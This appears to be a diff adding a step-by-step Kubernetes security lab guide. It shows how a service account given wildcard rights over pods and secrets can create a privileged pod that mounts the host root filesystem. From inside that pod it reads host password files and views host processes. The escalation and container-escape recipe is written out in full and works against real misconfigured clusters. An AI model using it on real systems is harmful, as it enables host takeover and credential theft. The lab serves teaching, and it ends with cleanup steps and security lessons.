@@ -1,0 +1,388 @@
+# Kubernetes Risky Permission Lab - Detailed Step-by-Step Commands with Explanations
+
+## Prerequisites Check
+```bash
+# Check if kubectl is installed
+kubectl version --client
+# This command shows the kubectl client version and confirms it's working
+
+# Check cluster connectivity
+kubectl cluster-info
+# This displays information about the Kubernetes cluster you're connected to
+```
+
+## Step 1: Manual Setup (Alternative to setup.sh)
+
+### 1.1 Create Service Account
+```bash
+# Create a service account named 'risky-sa' in the default namespace
+kubectl create serviceaccount risky-sa -n default
+# This creates a service account that pods can use for authentication
+```
+
+### 1.2 Create ClusterRole with Risky Permissions
+```bash
+# Create a YAML file for the cluster role
+cat > risky-clusterrole.yaml << EOF
+apiVersion: rbac.authorization.k8s.io/v1
+kind: ClusterRole
+metadata:
+  name: risky-clusterrole
+rules:
+- apiGroups: [""]
+  resources: ["pods", "pods/exec", "pods/log", "secrets", "services", "deployments", "replicasets", "storageclasses"]
+  verbs: ["*"]
+- apiGroups: ["apps"]
+  resources: ["pods", "pods/exec", "pods/log", "secrets", "services", "deployments", "replicasets", "storageclasses"]
+  verbs: ["*"]
+- apiGroups: ["extensions"]
+  resources: ["pods", "pods/exec", "pods/log", "secrets", "services", "deployments", "replicasets", "storageclasses"]
+  verbs: ["*"]
+EOF
+
+# Apply the cluster role
+kubectl apply -f risky-clusterrole.yaml
+# This creates a cluster role with '*' (all) verbs on critical resources
+# The '*' means the service account can create, read, update, delete, patch, etc.
+```
+
+### 1.3 Create ClusterRoleBinding
+```bash
+# Create a YAML file for the cluster role binding
+cat > risky-clusterrolebinding.yaml << EOF
+apiVersion: rbac.authorization.k8s.io/v1
+kind: ClusterRoleBinding
+metadata:
+  name: risky-clusterrolebinding
+roleRef:
+  apiGroup: rbac.authorization.k8s.io
+  kind: ClusterRole
+  name: risky-clusterrole
+subjects:
+- kind: ServiceAccount
+  name: risky-sa
+  namespace: default
+EOF
+
+# Apply the cluster role binding
+kubectl apply -f risky-clusterrolebinding.yaml
+# This binds the risky service account to the risky cluster role
+# Now the service account has all the permissions defined in the cluster role
+```
+
+### 1.4 Create Vulnerable Pod
+```bash
+# Create a YAML file for the vulnerable pod
+cat > vulnerable-pod.yaml << EOF
+apiVersion: v1
+kind: Pod
+metadata:
+  name: vulnerable-pod
+  namespace: default
+spec:
+  serviceAccountName: risky-sa
+  containers:
+  - name: vulnerable-container
+    image: alpine:latest
+    command: ["/bin/sh"]
+    args: ["-c", "apk add --no-cache curl && curl -LO https://dl.k8s.io/release/\$(curl -L -s https://dl.k8s.io/release/stable.txt)/bin/linux/amd64/kubectl && chmod +x kubectl && mv kubectl /tmp/kubectl && sleep 3600"]
+EOF
+
+# Apply the vulnerable pod
+kubectl apply -f vulnerable-pod.yaml
+# This creates a pod that uses the risky service account
+# The pod downloads kubectl binary to /tmp/kubectl for later use
+```
+
+## Step 2: Verify Setup
+
+### 2.1 Check Pod Status
+```bash
+# Check if the vulnerable pod is running
+kubectl get pods -n default
+# This shows all pods in the default namespace and their status
+
+# Get detailed information about the vulnerable pod
+kubectl describe pod vulnerable-pod -n default
+# This shows detailed information including events, volumes, and container status
+```
+
+### 2.2 Wait for Pod to be Ready
+```bash
+# Wait for the pod to be in Running state
+kubectl wait --for=condition=Ready pod/vulnerable-pod --timeout=60s
+# This command waits until the pod is ready or times out after 60 seconds
+```
+
+### 2.3 Verify Service Account
+```bash
+# Check the service account
+kubectl get serviceaccount risky-sa -n default -o yaml
+# This shows the service account configuration including any secrets/tokens
+```
+
+### 2.4 Check Permissions
+```bash
+# Check what permissions the pod has
+kubectl exec vulnerable-pod -n default -- /tmp/kubectl auth can-i --list
+# This runs kubectl auth can-i --list from inside the vulnerable pod
+# It shows all the permissions the service account has
+```
+
+## Step 3: Manual Exploitation (Alternative to exploit.py)
+
+### 3.1 Create Privileged Pod YAML
+```bash
+# Create a YAML file for the attack pod
+cat > attack-pod.yaml << EOF
+apiVersion: v1
+kind: Pod
+metadata:
+  name: attack-pentest01
+  namespace: default
+spec:
+  hostNetwork: true
+  hostPID: true
+  hostIPC: true
+  containers:
+  - name: attacker
+    image: alpine:latest
+    securityContext:
+      privileged: true
+      runAsUser: 0
+    command: ["/bin/sh"]
+    args: ["-c", "sleep 3600"]
+    volumeMounts:
+    - name: host-root
+      mountPath: /host
+      readOnly: false
+    - name: proc
+      mountPath: /hostproc
+      readOnly: false
+    - name: sys
+      mountPath: /hostsys
+      readOnly: false
+  volumes:
+  - name: host-root
+    hostPath:
+      path: /
+      type: Directory
+  - name: proc
+    hostPath:
+      path: /proc
+      type: Directory
+  - name: sys
+    hostPath:
+      path: /sys
+      type: Directory
+  restartPolicy: Never
+EOF
+
+# Copy the YAML file to the vulnerable pod
+kubectl cp attack-pod.yaml default/vulnerable-pod:/tmp/attack-pod.yaml
+# This copies the attack pod YAML to the vulnerable pod's /tmp directory
+```
+
+### 3.2 Create Attack Pod from Vulnerable Pod
+```bash
+# Apply the attack pod YAML from within the vulnerable pod
+kubectl exec vulnerable-pod -n default -- /tmp/kubectl apply -f /tmp/attack-pod.yaml
+# This uses the kubectl binary inside the vulnerable pod to create the attack pod
+# Since the vulnerable pod has '*' permissions on pods, it can create new pods
+```
+
+### 3.3 Wait for Attack Pod
+```bash
+# Wait for the attack pod to be ready
+kubectl wait --for=condition=Ready pod/attack-pentest01 --timeout=60s
+# This waits until the attack pod is running
+```
+
+## Step 4: Verify Attack Pod
+
+### 4.1 Check Attack Pod Status
+```bash
+# Check if both pods are running
+kubectl get pods -n default
+# This should show both vulnerable-pod and attack-pentest01 as Running
+```
+
+### 4.2 Check Attack Pod Security Context
+```bash
+# Check the security context of the attack pod
+kubectl get pod attack-pentest01 -n default -o jsonpath='{.spec.containers[0].securityContext}'
+# This shows the security context including privileged: true and runAsUser: 0
+```
+
+### 4.3 Check Volume Mounts
+```bash
+# Check what volumes are mounted
+kubectl get pod attack-pentest01 -n default -o jsonpath='{.spec.volumes}'
+# This shows the volume mounts including host filesystem at /
+```
+
+## Step 5: Access and Explore
+
+### 5.1 Access Attack Pod
+```bash
+# Exec into the attack pod
+kubectl exec -it attack-pentest01 -n default -- /bin/sh
+# This gives you an interactive shell inside the attack pod
+```
+
+### 5.2 Explore Host Access (Inside Attack Pod)
+```bash
+# Check current user (should be root)
+whoami
+# This should show 'root' since runAsUser: 0
+
+# Check user ID
+id
+# This should show uid=0(root) gid=0(root)
+
+# List host processes
+ps aux | head -10
+# This shows processes running on the host (not just in the container)
+
+# Explore host filesystem
+ls -la /host/
+# This shows the host filesystem mounted at /host
+
+# Check sensitive files
+cat /host/etc/passwd
+# This shows the host's password file
+
+# Check shadow file
+ls -la /host/etc/shadow
+# This shows the host's shadow file (password hashes)
+
+# Check host network interfaces
+ip addr show
+# This shows host network interfaces since hostNetwork: true
+
+# Check mounted filesystems
+df -h
+# This shows filesystem usage on the host
+
+# Check host kernel
+uname -a
+# This shows the host kernel information
+
+# Check host containers
+ls /hostproc/
+# This shows host processes since hostPID: true
+```
+
+## Step 6: Understanding What Happened
+
+### 6.1 Check Service Account Permissions
+```bash
+# Check what the risky service account can do
+kubectl auth can-i --list --as=system:serviceaccount:default:risky-sa
+# This shows all permissions for the risky service account
+```
+
+### 6.2 Check Cluster Role Details
+```bash
+# Get detailed cluster role information
+kubectl get clusterrole risky-clusterrole -o yaml
+# This shows the exact permissions defined in the cluster role
+```
+
+### 6.3 Check Cluster Role Binding
+```bash
+# Get cluster role binding details
+kubectl get clusterrolebinding risky-clusterrolebinding -o yaml
+# This shows how the service account is bound to the cluster role
+```
+
+## Step 7: Cleanup
+
+### 7.1 Delete Attack Pod
+```bash
+# Delete the attack pod
+kubectl delete pod attack-pentest01 -n default
+# This removes the privileged attack pod
+```
+
+### 7.2 Delete Vulnerable Pod
+```bash
+# Delete the vulnerable pod
+kubectl delete pod vulnerable-pod -n default
+# This removes the vulnerable pod
+```
+
+### 7.3 Delete Service Account
+```bash
+# Delete the risky service account
+kubectl delete serviceaccount risky-sa -n default
+# This removes the service account
+```
+
+### 7.4 Delete Cluster Role
+```bash
+# Delete the risky cluster role
+kubectl delete clusterrole risky-clusterrole
+# This removes the cluster role with risky permissions
+```
+
+### 7.5 Delete Cluster Role Binding
+```bash
+# Delete the cluster role binding
+kubectl delete clusterrolebinding risky-clusterrolebinding
+# This removes the binding between service account and cluster role
+```
+
+### 7.6 Clean Up YAML Files
+```bash
+# Remove temporary YAML files
+rm -f risky-clusterrole.yaml risky-clusterrolebinding.yaml vulnerable-pod.yaml attack-pod.yaml
+# This removes the temporary YAML files created during setup
+```
+
+### 7.7 Verify Cleanup
+```bash
+# Check that everything is cleaned up
+kubectl get pods -n default
+kubectl get serviceaccounts -n default
+kubectl get clusterroles | grep risky
+kubectl get clusterrolebindings | grep risky
+# These commands should show no risky resources remaining
+```
+
+## What Each Step Accomplishes
+
+### Setup Phase:
+- **Service Account**: Creates an identity for the pod
+- **Cluster Role**: Defines what permissions are available
+- **Cluster Role Binding**: Links the service account to the permissions
+- **Vulnerable Pod**: Creates a pod that uses the risky service account
+
+### Exploitation Phase:
+- **Permission Check**: Verifies the pod has dangerous permissions
+- **Attack Pod Creation**: Uses the permissions to create a privileged pod
+- **Host Access**: The attack pod can access host filesystem, processes, and network
+
+### Key Security Concepts Demonstrated:
+- **Principle of Least Privilege Violation**: Service account has excessive permissions
+- **Privilege Escalation**: Using pod creation permissions to gain host access
+- **Container Escape**: Privileged containers can access host resources
+- **RBAC Misconfiguration**: Overly permissive role-based access control
+
+## Troubleshooting Commands
+```bash
+# Check pod logs if something goes wrong
+kubectl logs vulnerable-pod -n default
+kubectl logs attack-pentest01 -n default
+
+# Check events for errors
+kubectl get events -n default --sort-by='.lastTimestamp'
+
+# Check resource usage
+kubectl top nodes
+kubectl top pods -n default
+
+# Check cluster status
+kubectl cluster-info
+kubectl get nodes
+```
